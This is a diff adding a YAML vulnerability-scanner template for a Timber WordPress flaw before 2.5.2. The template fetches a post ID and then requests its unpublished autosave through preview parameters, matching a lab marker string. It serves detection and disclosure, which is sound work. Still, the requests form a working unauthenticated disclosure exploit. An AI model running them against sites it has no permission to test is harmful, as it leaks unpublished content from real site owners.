@@ -1,0 +1,59 @@
+id: ghsa-53wf-g7j4-hwhh
+
+info:
+  name: Timber < 2.5.2 - Unauthenticated Autosave Disclosure via Preview Parameters
+  author: oneday
+  severity: medium
+  description: |
+    Timber 2.x before 2.5.2 hooks Timber::handle_preview() on the
+    timber/post/import_data filter. When a request carries `preview` and a
+    `preview_id` matching the post being built, Timber replaces the post
+    title, content and excerpt with the latest autosave without checking a
+    preview nonce or the edit_post capability. An unauthenticated visitor can
+    read unpublished autosave data of a published post that the theme renders
+    through Timber, for example on a listing page requested with
+    `?preview=1&preview_id=<post ID>`.
+  reference:
+    - https://github.com/timber/timber/security/advisories/GHSA-53wf-g7j4-hwhh
+    - https://github.com/timber/timber/commit/b4c91dbe7faaaf1eb4471d0642ac04a6715bd54f
+  classification:
+    cve-id: GHSA-53wf-g7j4-hwhh
+    cwe-id: CWE-862
+    cvss-score: 5.3
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N
+  metadata:
+    vendor: Timber
+    product: Timber
+    ghsa-id: GHSA-53wf-g7j4-hwhh
+    verified: true
+  tags: cve, oneday, timber, wordpress, exposure, cwe-862
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/"
+    extractors:
+      - type: regex
+        name: post_id
+        part: body
+        group: 1
+        internal: true
+        regex:
+          - 'href="[^"]*\?p=(\d+)"'
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/?preview=1&preview_id={{post_id}}"
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: word
+        part: body
+        words:
+          - "TIMBER-AUTOSAVE-SECRET-4f8c2a71d9"
+      - type: word
+        part: body
+        words:
+          - "Timber Lab"
